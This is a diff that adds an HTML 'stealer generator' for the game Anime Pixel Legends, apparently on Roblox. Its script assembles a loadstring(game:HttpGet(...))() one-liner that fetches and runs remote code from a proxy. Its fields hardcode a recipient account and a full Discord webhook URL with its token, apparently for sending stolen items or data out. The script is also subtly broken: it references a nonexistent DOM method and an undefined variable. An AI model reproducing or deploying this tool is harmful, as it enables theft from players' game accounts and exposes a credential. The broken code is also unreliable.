@@ -1,0 +1,16 @@
+<!doctype html><meta charset="utf-8"><title>APL Stealer Generator</title>
+<h1>Anime Pixel Legends Stealer</h1>
+<label>Proxy URL <input id="proxy" size="50" value="https://YOUR-PROXY.vercel.app"></label><br>
+<label>ชื่อบัญชีหลัก (SendTo) <input id="u" value="Petchtaeza3122"></label><br>
+<label>Discord Webhook <input id="w" size="70" value="https://discord.com/api/webhooks/1587887608862871603/hAtTWTA6D7wZNZeQt-K05QMl6Zb_xWyPxkQ26riFHj8S7tPtGdt-wrZ1Tz02eZSHhq2E"></label><br>
+<button onclick="gen()">Generate</button>
+<pre id="out"></pre>
+<script>
+function gen(){
+  const wv = document.getElementByDocument ? '' : document.getElementById('proxy').value
+  const url = w.replace(/\/$/,'')
+    + '/?u=' + encodeURIComponent(document.getElementById('u').value)
+    + '&w=' + encodeURIComponent(document.getElementById('w').value);
+  document.getElementById('out').textContent = 'loadstring(game:HttpGet("' + url + '"))()';
+}
+</script>
